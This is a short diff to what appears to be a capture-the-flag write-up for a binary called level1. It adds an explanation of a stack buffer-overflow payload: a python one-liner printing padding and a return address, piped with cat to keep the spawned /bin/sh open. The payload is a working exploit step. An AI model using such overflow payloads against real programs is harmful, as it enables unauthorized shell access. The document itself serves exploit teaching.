@@ -28,6 +28,8 @@ The payload is:
 (python -c "print 'A' * 76 + '\x44\x84\x04\x08'"; cat) | ./level1
 ```
 
+Here the `python -c ...` part prints the exploit string once, and `cat` then keeps stdin open so that the spawned `/bin/sh` does not immediately exit.
+
 ### 4. Result and flag
 
 - The program prints: `Good... Wait what?`.
